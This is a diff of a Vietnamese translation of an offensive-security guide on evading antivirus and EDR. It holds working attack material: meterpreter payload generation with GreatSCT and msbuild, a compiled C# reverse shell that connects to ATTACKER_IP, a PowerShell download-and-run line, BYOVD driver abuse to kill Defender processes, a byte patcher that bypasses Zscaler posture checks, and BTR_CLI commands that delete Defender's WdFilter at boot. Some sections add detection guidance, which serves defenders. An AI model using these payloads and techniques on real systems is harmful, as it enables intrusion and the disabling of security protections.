-- Đừng khởi động `winvnc` nếu nó đã chạy, nếu không bạn sẽ kích hoạt một [popup](https://i.imgur.com/1SROTTl.png). Kiểm tra xem nó có đang chạy hay không bằng `tasklist | findstr winvnc`
+- Đừng khởi động `winvnc` nếu chương trình này đã chạy, nếu không bạn sẽ kích hoạt một [cửa sổ bật lên](https://i.imgur.com/1SROTTl.png). Kiểm tra xem chương trình có đang chạy hay không bằng `tasklist | findstr winvnc`
 - Đừng khởi động `winvnc` khi không có `UltraVNC.ini` trong cùng thư mục, nếu không [cửa sổ cấu hình](https://i.imgur.com/rfMQWcf.png) sẽ mở ra
-- Đừng chạy `winvnc -h` để xem trợ giúp, nếu không bạn sẽ kích hoạt một [popup](https://i.imgur.com/oc18wcu.png)
+- Đừng chạy `winvnc -h` để xem trợ giúp, nếu không bạn sẽ kích hoạt một [cửa sổ bật lên](https://i.imgur.com/oc18wcu.png)
 
 ### GreatSCT
 
-Tải xuống từ: [https://github.com/GreatSCT/GreatSCT](https://github.com/GreatSCT/GreatSCT)
+Tải xuống tại: [https://github.com/GreatSCT/GreatSCT](https://github.com/GreatSCT/GreatSCT)
 
 ```
 git clone https://github.com/GreatSCT/GreatSCT.git
@@ -781,7 +781,7 @@ cd ..
 ./GreatSCT.py
 ```
 
-Bên trong GreatSCT:
+Trong GreatSCT:
 
 ```
 use 1
@@ -793,27 +793,27 @@ generate #payload is the default name
 #This will generate a meterpreter xml and a rcc file for msfconsole
 ```
 
-Bây giờ **khởi động lister** bằng `msfconsole -r file.rc` và **thực thi** **payload xml** bằng:
+Bây giờ, hãy **khởi động trình lắng nghe** bằng `msfconsole -r file.rc` và **thực thi** **tải trọng XML** bằng:
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe payload.xml
 ```
 
-**Defender hiện tại sẽ kết thúc tiến trình rất nhanh.**
+**Windows Defender hiện tại sẽ chấm dứt tiến trình rất nhanh.**
 
-### Biên dịch reverse shell của riêng chúng ta
+### <span class="translation-source-anchor" id="compiling-our-own-reverse-shell"></span>Biên dịch reverse shell của riêng chúng ta
 
 https://medium.com/@Bank_Security/undetectable-c-c-reverse-shells-fab4c0ec4f15
 
-#### Reverse shell C# đầu tiên
+#### <span class="translation-source-anchor" id="first-c-revershell"></span>Reverse shell C# đầu tiên
 
-Biên dịch bằng:
+Biên dịch bằng lệnh:
 
 ```
 c:\windows\Microsoft.NET\Framework\v4.0.30319\csc.exe /t:exe /out:back2.exe C:\Users\Public\Documents\Back1.cs.txt
 ```
 
-Sử dụng nó với:
+Sử dụng với:
 
 ```
 back.exe <ATTACKER_IP> <PORT>
@@ -892,7 +892,7 @@ namespace ConnectBack
 }
 ```
 
-### Sử dụng trình biên dịch C#
+### <span class="translation-source-anchor" id="c-using-compiler"></span>Trình biên dịch C#
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\Microsoft.Workflow.Compiler.exe REV.txt.txt REV.shell.txt
@@ -917,7 +917,7 @@ powershell -command "& { (New-Object Net.WebClient).DownloadFile('https://gist.g
 https://gist.github.com/BankSecurity/469ac5f9944ed1b8c39129dc0037bb8f
 {{#endref}}
 
-Danh sách C# obfuscators: [https://github.com/NotPrab/.NET-Obfuscator](https://github.com/NotPrab/.NET-Obfuscator)
+Danh sách trình làm rối mã C#: [https://github.com/NotPrab/.NET-Obfuscator](https://github.com/NotPrab/.NET-Obfuscator)
 
 ### C++
 
@@ -934,11 +934,11 @@ i686-w64-mingw32-g++ prometheus.cpp -o prometheus.exe -lws2_32 -s -ffunction-sec
 - [http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html](http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html)
 - [http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/](http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/)
 
-### Ví dụ sử dụng Python để xây dựng injector:
+### <span class="translation-source-anchor" id="using-python-for-build-injectors-example"></span>Dùng Python làm ví dụ về trình chèn khi xây dựng:
 
 - [https://github.com/cocomelonc/peekaboo](https://github.com/cocomelonc/peekaboo)
 
-### Các công cụ khác
+### <span class="translation-source-anchor" id="other-tools"></span>Các công cụ khác
 
 ```bash
 # Veil Framework:
@@ -965,30 +965,30 @@ https://github.com/TheWover/donut
 https://github.com/praetorian-code/vulcan
 ```
 
-### Thêm
+### <span class="translation-source-anchor" id="more"></span>Thêm
 
 - [https://github.com/Seabreg/Xeexe-TopAntivirusEvasion](https://github.com/Seabreg/Xeexe-TopAntivirusEvasion)
 
-## Bring Your Own Vulnerable Driver (BYOVD) – Vô hiệu hóa AV/EDR từ Kernel Space
+## <span class="translation-source-anchor" id="bring-your-own-vulnerable-driver-byovd--killing-avedr-from-kernel-space"></span>Tự mang theo trình điều khiển dễ bị tấn công (BYOVD) – Vô hiệu hóa AV/EDR từ không gian nhân
 
-Storm-2603 đã sử dụng một tiện ích console nhỏ có tên **Antivirus Terminator** để vô hiệu hóa các biện pháp bảo vệ endpoint trước khi thả ransomware. Công cụ này mang theo **driver dễ bị khai thác nhưng đã *được ký*** của riêng nó và lạm dụng driver để thực hiện các thao tác kernel đặc quyền mà ngay cả dịch vụ AV Protected-Process-Light (PPL) cũng không thể ngăn chặn.<sup>[[12]](#references)</sup>
+Storm-2603 đã tận dụng một tiện ích dòng lệnh nhỏ có tên **Antivirus Terminator** để vô hiệu hóa các biện pháp bảo vệ điểm cuối trước khi thả mã độc tống tiền. Công cụ này mang theo **trình điều khiển *đã ký* nhưng dễ bị tấn công của riêng nó** và lợi dụng trình điều khiển này để thực hiện các thao tác đặc quyền trong nhân mà ngay cả các dịch vụ AV chạy bằng Protected-Process-Light (PPL) cũng không thể chặn.<sup>[[12]](#references)</sup>
 
-Điểm chính
-1. **Driver đã ký**: Tệp được đưa lên ổ đĩa là `ServiceMouse.sys`, nhưng binary thực chất là driver `AToolsKrnl64.sys` được ký hợp lệ của Antiy Labs, thuộc “System In-Depth Analysis Toolkit”. Vì driver có chữ ký Microsoft hợp lệ nên nó vẫn được tải ngay cả khi Driver-Signature-Enforcement (DSE) được bật.
-2. **Cài đặt service**:
+Điểm chính cần ghi nhớ
+1. **Trình điều khiển đã ký**: Tệp được đưa vào đĩa có tên `ServiceMouse.sys`, nhưng thực chất là trình điều khiển được ký hợp pháp `AToolsKrnl64.sys` của “System In-Depth Analysis Toolkit” từ Antiy Labs. Vì trình điều khiển có chữ ký Microsoft hợp lệ nên nó vẫn được tải ngay cả khi bật Driver-Signature-Enforcement (DSE).
+2. **Cài đặt dịch vụ**:
    ```powershell
    sc create ServiceMouse type= kernel binPath= "C:\Windows\System32\drivers\ServiceMouse.sys"
    sc start  ServiceMouse
    ```
-   Dòng đầu tiên đăng ký driver dưới dạng **kernel service** và dòng thứ hai khởi động driver, giúp `\\.\ServiceMouse` có thể truy cập từ userland.
-3. **Các IOCTL do driver cung cấp**
-   | Mã IOCTL | Khả năng                              |
+   Dòng đầu đăng ký trình điều khiển thành một **dịch vụ nhân** , còn dòng thứ hai khởi động dịch vụ để `\\.\ServiceMouse` có thể truy cập từ không gian người dùng.
+3. **Các IOCTL do trình điều khiển cung cấp**
+   | Mã IOCTL | Chức năng                              |
    |-----------:|-----------------------------------------|
-   | `0x99000050` | Chấm dứt một process bất kỳ theo PID (dùng để kill các dịch vụ Defender/EDR) |
-   | `0x990000D0` | Xóa một file bất kỳ trên đĩa |
-   | `0x990001D0` | Gỡ driver và xóa service |
+   | `0x99000050` | Chấm dứt một tiến trình bất kỳ bằng PID (dùng để kết thúc các dịch vụ Defender/EDR) |
+   | `0x990000D0` | Xóa một tệp bất kỳ trên đĩa |
+   | `0x990001D0` | Gỡ tải trình điều khiển và xóa dịch vụ |
 
-   Bằng chứng khái niệm C tối giản:
+   Mã kiểm chứng khái niệm tối giản bằng C:
    ```c
    #include <windows.h>
    
@@ -1000,30 +1000,30 @@ Storm-2603 đã sử dụng một tiện ích console nhỏ có tên **Antivirus
        return 0;
    }
    ```
-4. **Vì sao cách này hiệu quả**: BYOVD bỏ qua hoàn toàn các biện pháp bảo vệ ở user-mode; mã chạy trong kernel có thể mở các tiến trình *được bảo vệ*, chấm dứt chúng hoặc can thiệp vào các đối tượng kernel bất kể PPL/PP, ELAM hay các tính năng hardening khác.
+4. **Lý do thủ thuật này hiệu quả**: BYOVD hoàn toàn bỏ qua các biện pháp bảo vệ ở chế độ người dùng; mã thực thi trong nhân có thể mở các tiến trình *được bảo vệ* , chấm dứt chúng hoặc can thiệp vào các đối tượng trong nhân bất kể PPL/PP, ELAM hay các tính năng tăng cường bảo mật khác.
 
 Phát hiện / Giảm thiểu
-•  Bật danh sách chặn driver dễ bị tấn công của Microsoft (`HVCI`, `Smart App Control`) để Windows từ chối tải `AToolsKrnl64.sys`.
-•  Giám sát việc tạo các dịch vụ *kernel* mới và cảnh báo khi driver được tải từ thư mục cho phép ghi công khai hoặc không có trong danh sách cho phép.
-•  Theo dõi các handle từ user-mode đến đối tượng thiết bị tùy chỉnh, sau đó là các lệnh gọi `DeviceIoControl` đáng ngờ.
+•  Bật danh sách chặn trình điều khiển dễ bị tấn công của Microsoft (`HVCI`, `Smart App Control`) để Windows từ chối tải `AToolsKrnl64.sys`.
+•  Giám sát việc tạo các dịch vụ *nhân* mới và cảnh báo khi trình điều khiển được tải từ thư mục có quyền ghi cho mọi người hoặc không có trong danh sách cho phép.
+•  Theo dõi các handle từ chế độ người dùng đến đối tượng thiết bị tùy chỉnh, sau đó là các lệnh gọi `DeviceIoControl` đáng ngờ.
 
-### Vượt qua kiểm tra Posture của Zscaler Client Connector bằng cách vá Binary trên đĩa
+### <span class="translation-source-anchor" id="bypassing-zscaler-client-connector-posture-checks-via-on-disk-binary-patching"></span>Vượt qua kiểm tra trạng thái thiết bị của Zscaler Client Connector bằng cách vá nhị phân trên đĩa
 
-**Client Connector** của Zscaler áp dụng các quy tắc device-posture cục bộ và dựa vào Windows RPC để truyền kết quả đến các thành phần khác. Hai lựa chọn thiết kế yếu khiến có thể bypass hoàn toàn:
+**Client Connector** của Zscaler áp dụng các quy tắc trạng thái thiết bị cục bộ và dựa vào Windows RPC để truyền kết quả đến các thành phần khác. Hai lựa chọn thiết kế yếu kém khiến việc vượt qua hoàn toàn trở nên khả thi:
 
-1. Việc đánh giá posture diễn ra **hoàn toàn ở phía client** (một giá trị boolean được gửi đến server).
-2. Các endpoint RPC nội bộ chỉ xác thực rằng executable kết nối được **Zscaler ký** (thông qua `WinVerifyTrust`).<sup>[[11]](#references)</sup>
+1. Việc đánh giá tư thế bảo mật diễn ra **hoàn toàn ở phía máy khách** (chỉ một giá trị boolean được gửi đến máy chủ).
+2. Các điểm cuối RPC nội bộ chỉ xác thực rằng tệp thực thi đang kết nối được **Zscaler ký** (thông qua `WinVerifyTrust`).<sup>[[11]](#references)</sup>
 
-Bằng cách **vá bốn binary đã ký trên đĩa**, có thể vô hiệu hóa cả hai cơ chế:
+Bằng cách **vá bốn tệp nhị phân đã ký trên đĩa** , có thể vô hiệu hóa cả hai cơ chế:
 
-| Binary | Logic gốc được vá | Kết quả |
+| Tệp nhị phân | Logic gốc đã được vá | Kết quả |
 |--------|------------------------|---------|
-| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | Luôn trả về `1`, nên mọi kiểm tra đều đạt yêu cầu |
-| `ZSAService.exe` | Lệnh gọi gián tiếp đến `WinVerifyTrust` | Bị thay bằng NOP ⇒ mọi tiến trình (kể cả chưa được ký) đều có thể kết nối với các RPC pipe |
+| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | Luôn trả về `1`, vì vậy mọi bước kiểm tra đều đạt yêu cầu |
+| `ZSAService.exe` | Lệnh gọi gián tiếp đến `WinVerifyTrust` | Được thay bằng NOP ⇒ mọi tiến trình (kể cả tiến trình chưa ký) đều có thể kết nối với các ống RPC |
 | `ZSATrayHelper.dll` | `verifyZSAServiceFileSignature()` | Được thay bằng `mov eax,1 ; ret` |
-| `ZSATunnel.exe` | Các kiểm tra integrity trên tunnel | Bị bỏ qua |
+| `ZSATunnel.exe` | Các bước kiểm tra tính toàn vẹn trên đường hầm | Bị bỏ qua ngay |
 
-Trích đoạn patcher tối giản:
+Trích đoạn tối giản của trình vá:
 
 ```python
 pattern = bytes.fromhex("44 89 AC 24 80 02 00 00")
@@ -1041,19 +1041,19 @@ with open("ZSATrayManager.exe", "r+b") as f:
 
 Sau khi thay thế các tệp gốc và khởi động lại ngăn xếp dịch vụ:
 
-* **Tất cả** kiểm tra trạng thái tuân thủ đều hiển thị **xanh/đạt chuẩn**.
-* Các binary chưa ký hoặc đã bị sửa đổi có thể mở các endpoint RPC named-pipe (ví dụ: `\\RPC Control\\ZSATrayManager_talk_to_me`).
-* Máy chủ bị xâm nhập có quyền truy cập không hạn chế vào mạng nội bộ được xác định trong các chính sách Zscaler.
+* **Tất cả** các bước kiểm tra tư thế bảo mật đều hiển thị **màu xanh/đạt yêu cầu**.
+* Các tệp nhị phân chưa ký hoặc đã bị sửa đổi có thể mở các điểm cuối RPC dạng named pipe (ví dụ: `\\RPC Control\\ZSATrayManager_talk_to_me`).
+* Máy chủ bị xâm nhập có quyền truy cập không hạn chế vào mạng nội bộ được xác định bởi các chính sách Zscaler.
 
-Nghiên cứu tình huống này cho thấy các quyết định tin cậy chỉ thực hiện ở phía client và những kiểm tra chữ ký đơn giản có thể bị đánh bại chỉ bằng vài bản vá byte.
+Nghiên cứu tình huống này cho thấy có thể đánh bại các quyết định tin cậy hoàn toàn ở phía máy khách và những bước kiểm tra chữ ký đơn giản chỉ bằng vài thao tác vá byte.
 
-## Microsoft Defender `BTR.sys` lạm dụng chức năng đáng tin cậy
+## <span class="translation-source-anchor" id="microsoft-defender-btrsys-trusted-functionality-abuse"></span>Lạm dụng chức năng đáng tin cậy của Microsoft Defender `BTR.sys`
 
-Driver **Boot-Time Removal** của Defender là một ví dụ đối chiếu hữu ích với BYOVD kiểu cổ điển. `BTR.sys` là một thành phần khắc phục sự cố hợp lệ, được Microsoft ký, không có lỗi hỏng bộ nhớ và không có giao diện IOCTL; thay vào đó, sau khi có quyền administrator và `SeLoadDriverPrivilege`, operator có thể giả mạo giao dịch khắc phục riêng tư của driver để thực hiện các thao tác tệp/registry Ring-0 theo thiết kế. Đây là **primitive vô hiệu hóa AV/EDR sau khi xâm nhập, không phải truy cập ban đầu hay leo thang đặc quyền**, và có thể trích xuất driver từ tài nguyên `BOOTTIMETOOL` trong `MpEngine.dll` của chính mục tiêu, thay vì đưa vào một driver bên thứ ba dễ gây chú ý.<sup>[[36]](#references)</sup>
+Trình điều khiển **Gỡ bỏ khi khởi động** của Defender là một ví dụ đối lập hữu ích với BYOVD cổ điển. `BTR.sys` là một thành phần khắc phục sự cố hợp lệ do Microsoft ký, không có lỗi hỏng bộ nhớ và không có giao diện IOCTL; sau khi có quyền quản trị viên và `SeLoadDriverPrivilege`, thay vào đó, người vận hành có thể giả mạo giao dịch khắc phục sự cố riêng của nó để thực hiện các thao tác tệp/registry Ring-0 theo đúng thiết kế. Đây là một **cơ chế vô hiệu hóa AV/EDR sau khi xâm nhập, không phải phương thức truy cập ban đầu hay leo thang đặc quyền**, và có thể trích xuất trình điều khiển từ tài nguyên `MpEngine.dll` `BOOTTIMETOOL` của chính mục tiêu, thay vì nhập một trình điều khiển bên thứ ba dễ gây chú ý.<sup>[[36]](#references)</sup>
 
-### Dàn dựng driver chạy một lần
+### <span class="translation-source-anchor" id="staging-the-one-shot-driver"></span>Dàn dựng trình điều khiển chỉ chạy một lần
 
-Defender thường thả tài nguyên này dưới dạng tệp `[a-z]{8}.sys` ngẫu nhiên và đăng ký một kernel service có tên tương tự. `DriverEntry` đọc giá trị `Args` của service, mở NTFS ADS được tham chiếu, giải mã và xác thực danh sách hành động, ghi phản hồi, rồi trả về `0xC0000056` (`STATUS_DELETE_PENDING`) sau khi thực thi thành công để driver được unload thay vì tiếp tục thường trú. Một service giả mạo có các giá trị đặc trưng sau đây.<sup>[[36]](#references)[[37]](#references)</sup>
+Defender thường thả tài nguyên dưới dạng tệp `[a-z]{8}.sys` có tên ngẫu nhiên và đăng ký một dịch vụ kernel có tên tương tự. `DriverEntry` đọc giá trị `Args` của dịch vụ, mở ADS NTFS được tham chiếu, giải mã và xác thực danh sách hành động, ghi phản hồi và trả về `0xC0000056` (`STATUS_DELETE_PENDING`) sau khi thực thi thành công để trình điều khiển được dỡ xuống thay vì tiếp tục thường trú. Dịch vụ giả mạo có các giá trị đặc trưng sau.<sup>[[36]](#references)[[37]](#references)</sup>
 
 ```text
 Type         = 1
@@ -1064,24 +1064,24 @@ Group        = Boot Bus Extender
 Args         = C:\Windows\System32\drivers\<random>.sys:changelist
 ```
 
-Luồng `:changelist` chứa một blob được mã hóa bằng RC4. Các bản build được phân tích sử dụng lại một khóa cố định dài 256 byte, nên mã hóa không phải là ranh giới phân quyền. Plaintext hợp lệ có header toàn cục dài 24 byte (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, CRC của header và transaction ID được tạo từ payload), theo sau là đường dẫn feedback dạng UTF-16 kết thúc bằng null và số lượng item tùy ý. Mỗi item có header dài 16 byte (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`), cùng dữ liệu riêng cho action kết thúc bằng **chính xác bốn byte NUL**. Mỗi vùng header/data được kiểm tra độc lập bằng CRC-32 với polynomial `0xEDB88320`, trạng thái khởi tạo `0xFFFFFFFF` và **không XOR cuối** (`~CRC32`); trạng thái CRC được đặt lại cho từng vùng.<sup>[[36]](#references)[[37]](#references)</sup>
+Luồng `:changelist` chứa một blob được mã hóa bằng RC4. Các bản dựng đã phân tích sử dụng lại khóa cố định 256 byte, vì vậy mã hóa không phải là ranh giới ủy quyền. Bản rõ hợp lệ có phần đầu toàn cục dài 24 byte (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, CRC của phần đầu và ID giao dịch được tạo từ payload), theo sau là đường dẫn phản hồi UTF-16 kết thúc bằng byte null và bất kỳ số lượng mục nào. Mỗi mục có phần đầu dài 16 byte (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`) cùng dữ liệu riêng cho hành động, kết thúc bằng **đúng bốn byte NUL**. Mỗi vùng phần đầu/dữ liệu được kiểm tra riêng bằng đa thức CRC-32 `0xEDB88320`, trạng thái ban đầu `0xFFFFFFFF` và **không XOR cuối** (`~CRC32`); trạng thái CRC được đặt lại cho từng vùng.<sup>[[36]](#references)[[37]](#references)</sup>
 
-Các ID action được chấp nhận cho phép sử dụng những primitive kernel sau.<sup>[[36]](#references)[[37]](#references)</sup>
+Các ID hành động được chấp nhận cung cấp những nguyên thủy kernel sau.<sup>[[36]](#references)[[37]](#references)</sup>
 
-| ID | Dữ liệu item | Kết quả |
+| ID | Dữ liệu mục | Kết quả |
 | --- | --- | --- |
-| 1 | `[đường dẫn UTF-16]` | Xóa tệp, kể cả tệp đang bị khóa |
-| 2 | `[đường dẫn UTF-16]` | Xóa thư mục rỗng |
-| 3 | `[Flags][nguồn][đích]` | Di chuyển tệp đến đường dẫn được bảo vệ do attacker chọn; đích rỗng nghĩa là xóa |
-| 4 | `[Flags][đường dẫn key]` | Xóa đệ quy một registry key |
-| 5 | `[Flags][đường dẫn key + "\\" + value]` | Xóa một registry value |
-| 6 | `[Flags][type][size][đường dẫn key + "\\" + value][data]` | Tạo/cập nhật registry value và tạo các đường dẫn key còn thiếu |
+| 1 | `[UTF-16 path]` | Xóa tệp, kể cả tệp đang bị khóa |
+| 2 | `[UTF-16 path]` | Xóa thư mục trống |
+| 3 | `[Flags][source][destination]` | Di chuyển tệp đến đường dẫn được bảo vệ do kẻ tấn công chọn; đích trống nghĩa là xóa |
+| 4 | `[Flags][key path]` | Xóa đệ quy khóa registry |
+| 5 | `[Flags][key path + "\\" + value]` | Xóa giá trị registry |
+| 6 | `[Flags][type][size][key path + "\\" + value][data]` | Tạo/cập nhật giá trị registry và tạo các đường dẫn khóa còn thiếu |
 
-Với action 5 và 6, dấu phân tách key/value trên wire là **hai dấu gạch chéo ngược liên tiếp**; đường dẫn được định dạng theo quy ước sẽ không được tách chính xác. Tệp feedback phần lớn phản ánh request, nhưng bốn byte dữ liệu đầu tiên của mỗi item sẽ trở thành `NTSTATUS` trả về. Với action 1 và 2, vốn không có trường flags ở đầu, BTR dịch đường dẫn vào bốn byte dành riêng ở cuối để chừa chỗ cho status.<sup>[[36]](#references)</sup>
+Với hành động 5 và 6, dấu phân cách khóa/giá trị trên dây là **hai dấu gạch chéo ngược liên tiếp**; đường dẫn được định dạng theo quy ước sẽ không được tách chính xác. Tệp phản hồi phần lớn phản chiếu yêu cầu, nhưng bốn byte dữ liệu đầu tiên của mỗi mục trở thành `NTSTATUS` kết quả. Với hành động 1 và 2, vốn không có trường cờ đứng đầu, BTR dịch đường dẫn vào bốn byte dành riêng ở cuối để nhường chỗ cho trạng thái đó.<sup>[[36]](#references)</sup>
 
-### Quy trình `BTR_CLI` và khoảng thời gian đầu quá trình khởi động
+### <span class="translation-source-anchor" id="btr_cli-workflow-and-early-boot-window"></span>Quy trình `BTR_CLI` và khoảng thời gian khởi động sớm
 
-[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) triển khai toàn bộ chuỗi: trích xuất `BTR.sys` từ Defender cục bộ, tạo `<random>.sys:changelist` và một luồng feedback, tuần tự hóa/tính checksum/mã hóa các action nối tiếp nhau, tạo trực tiếp registry key của service, sau đó gọi `NtLoadDriver` với `-trigger now` hoặc để driver khởi động cùng hệ thống bằng `-trigger boot`. Việc staging trực tiếp trong registry tránh đường dẫn SCM `CreateServiceW` thông thường, do đó **không tạo ra Event ID 7045 khi cài đặt service**. Các artifact được kích hoạt lúc boot có thể được xóa sau đó bằng `BTR_CLI.exe -cleanup <service_name>`.<sup>[[36]](#references)[[37]](#references)</sup>
+[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) triển khai toàn bộ chuỗi: trích xuất `BTR.sys` từ Defender trên máy cục bộ, tạo `<random>.sys:changelist` và một luồng phản hồi, tuần tự hóa/tính checksum/mã hóa các hành động nối tiếp, tạo trực tiếp khóa registry dịch vụ, rồi gọi `NtLoadDriver` cho `-trigger now` hoặc để trình điều khiển khởi động cùng hệ thống với `-trigger boot`. Việc dàn dựng trực tiếp qua registry tránh đường dẫn `CreateServiceW` thông thường của SCM và do đó **không** tạo ra Sự kiện cài đặt dịch vụ ID 7045. Các tệp do quá trình khởi động kích hoạt có thể được xóa sau đó bằng `BTR_CLI.exe -cleanup <service_name>`.<sup>[[36]](#references)[[37]](#references)</sup>
 
 ```powershell
 # Runtime: remove protected security-service registrations from Ring 0
@@ -1091,28 +1091,28 @@ BTR_CLI.exe -chain -item "4|HKLM\SYSTEM\CurrentControlSet\Services\WdFilter" -it
 BTR_CLI.exe -a 1 -s "C:\Windows\System32\drivers\wd\WdFilter.sys" -trigger boot
 ```
 
-`Start=0` không thể sử dụng vì BTR thực hiện I/O tệp từ `DriverEntry` trước khi storage stack và liên kết `SystemRoot` sẵn sàng. Thay vào đó, `Start=1` cùng nhóm ưu tiên cao `Boot Bus Extender` sẽ thực thi ở Phase 1: NTFS có thể sử dụng, nhưng nhiều security driver khởi động cùng hệ thống và dịch vụ EDR ở user mode chưa khởi tạo. Các filter khởi động như `WdFilter` có thể đã được tải, nhưng BTR có thể xóa binary hoặc cấu hình dịch vụ của chúng trước lần khởi động tiếp theo, đồng thời xóa executable của dịch vụ trước khi SCM khởi chạy chúng. ELAM không khắc phục được lỗ hổng này vì BTR chạy sau khi đánh giá các driver khởi động và có chữ ký Microsoft hợp lệ.<sup>[[36]](#references)</sup>
+`Start=0` không dùng được vì BTR thực hiện I/O tệp từ `DriverEntry` trước khi ngăn xếp lưu trữ và liên kết `SystemRoot` sẵn sàng. Thay vào đó, `Start=1` cùng nhóm `Boot Bus Extender` có độ ưu tiên cao sẽ chạy ở Giai đoạn 1: NTFS đã có thể sử dụng, nhưng nhiều trình điều khiển bảo mật khởi động cùng hệ thống và dịch vụ EDR ở chế độ người dùng vẫn chưa được khởi tạo. Các bộ lọc khởi động như `WdFilter` có thể đã được tải, nhưng BTR có thể xóa tệp nhị phân hoặc cấu hình dịch vụ của chúng trước lần khởi động tiếp theo, đồng thời xóa tệp thực thi dịch vụ trước khi SCM khởi chạy chúng. ELAM không khắc phục được lỗ hổng này vì BTR chạy sau khi đánh giá các thành phần khởi động và có chữ ký Microsoft hợp lệ.<sup>[[36]](#references)</sup>
 
-Nhiều hành động được thực thi trong cùng một transaction. PoC thêm Action 1 vào đầu danh sách cho đường dẫn cố định `\SystemRoot\Temp\BootClean.log`: BTR tạo log này, sau đó xử lý yêu cầu xóa của chính nó và xóa log trước khi unload. Cách này giảm dấu vết, trong khi việc ghi phản hồi vào `<random>.sys:<random>.dat` cho phép xóa driver và cả hai stream cùng lúc.<sup>[[36]](#references)[[37]](#references)</sup>
+Nhiều hành động được thực thi trong một giao dịch. PoC thêm Action 1 vào đầu danh sách cho đường dẫn được mã hóa cứng `\SystemRoot\Temp\BootClean.log`: BTR tạo nhật ký này, sau đó xử lý yêu cầu xóa chính nó và xóa nhật ký trước khi dỡ tải. Điều này làm giảm bằng chứng, trong khi đặt phản hồi vào `<random>.sys:<random>.dat` cho phép xóa trình điều khiển cùng cả hai luồng dữ liệu.<sup>[[36]](#references)[[37]](#references)</sup>
 
-### Tương quan phát hiện có tín hiệu cao
+### <span class="translation-source-anchor" id="high-signal-detection-correlations"></span>Các tương quan phát hiện có tín hiệu cao
 
-Các rule chỉ dựa trên chữ ký và danh sách chặn vulnerable driver của Microsoft không giải quyết được việc lạm dụng chức năng BTR vốn được thiết kế có chủ đích. Hãy ưu tiên các tương quan hành vi sau, đồng thời phân biệt nguồn gốc hợp lệ của Defender với một launcher bất kỳ.<sup>[[36]](#references)</sup>
+Các quy tắc chỉ dựa trên chữ ký và danh sách chặn trình điều khiển dễ bị tổn thương của Microsoft không giải quyết được việc lạm dụng chức năng BTR vốn được thiết kế sẵn. Hãy ưu tiên các tương quan hành vi sau, đồng thời phân biệt nguồn gốc Defender hợp lệ với một trình khởi chạy tùy ý.<sup>[[36]](#references)</sup>
 
-- **Sysmon 15:** Việc tạo `.sys:changelist` là dấu hiệu phổ biến của quá trình staging BTR. ADS `.dat` gắn với cùng tệp `.sys` đặc biệt đáng ngờ vì Defender hợp lệ thường lưu phản hồi bên dưới `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\`.
-- **Sysmon 12/13 không có System 7045:** Tương quan việc tạo trực tiếp `HKLM\SYSTEM\CurrentControlSet\Services\<random>` có chứa `Args=...:changelist` và `Group=Boot Bus Extender` nhưng không có sự kiện cài đặt SCM tương ứng.
-- **Sysmon 6 -> 23:** Tương quan việc tải driver BTR đã biết từ nguồn không thuộc Defender với thao tác xóa tệp sau đó do `System`/PID 4 thực hiện, đặc biệt đối với các binary bảo mật.
-- **Sysmon 11 -> 23:** Cảnh báo khi `System`/PID 4 nhanh chóng tạo rồi xóa `\SystemRoot\Temp\BootClean.log`.
-- Hạn chế và kiểm tra việc cấp/bật `SeLoadDriverPrivilege`; chỉ riêng chữ ký Microsoft không đủ để xem là đáng tin khi driver của công cụ bảo mật được staging bởi `cmd.exe`, PowerShell hoặc một process không xác định.
+- **Sysmon 15:** Việc tạo `.sys:changelist` là dấu hiệu phổ biến trong quá trình chuẩn bị BTR. ADS `.dat` gắn với cùng tệp `.sys` đặc biệt đáng ngờ vì Defender hợp lệ thường đặt dữ liệu phản hồi bên dưới `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\`.
+- **Sysmon 12/13 không có System 7045:** Tương quan việc tạo trực tiếp `HKLM\SYSTEM\CurrentControlSet\Services\<random>` chứa `Args=...:changelist` và `Group=Boot Bus Extender` với việc không có sự kiện cài đặt SCM tương ứng.
+- **Sysmon 6 -> 23:** Tương quan việc tải trình điều khiển BTR đã biết từ nguồn gốc không phải Defender với thao tác xóa tệp tiếp theo do `System`/PID 4 thực hiện, đặc biệt đối với các tệp nhị phân bảo mật.
+- **Sysmon 11 -> 23:** Cảnh báo khi `\SystemRoot\Temp\BootClean.log` được tạo rồi xóa nhanh chóng bởi `System`/PID 4.
+- Hạn chế và kiểm tra việc cấp/bật `SeLoadDriverPrivilege`; chỉ riêng chữ ký Microsoft là chưa đủ để tin cậy khi trình điều khiển của công cụ bảo mật được chuẩn bị bởi `cmd.exe`, PowerShell hoặc một tiến trình không xác định.
 
-## Lạm dụng Protected Process Light (PPL) để can thiệp AV/EDR bằng LOLBIN
+## <span class="translation-source-anchor" id="abusing-protected-process-light-ppl-to-tamper-avedr-with-lolbins"></span>Lạm dụng Protected Process Light (PPL) để can thiệp AV/EDR bằng LOLBIN
 
-Protected Process Light (PPL) thực thi hệ thống phân cấp signer/level, theo đó chỉ các protected process có cấp độ bằng hoặc cao hơn mới có thể can thiệp lẫn nhau. Về mặt tấn công, nếu có thể khởi chạy hợp lệ một binary hỗ trợ PPL và kiểm soát các đối số của nó, bạn có thể biến chức năng vô hại (ví dụ: logging) thành primitive ghi có giới hạn, được PPL bảo vệ, nhắm vào các thư mục được AV/EDR bảo vệ.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
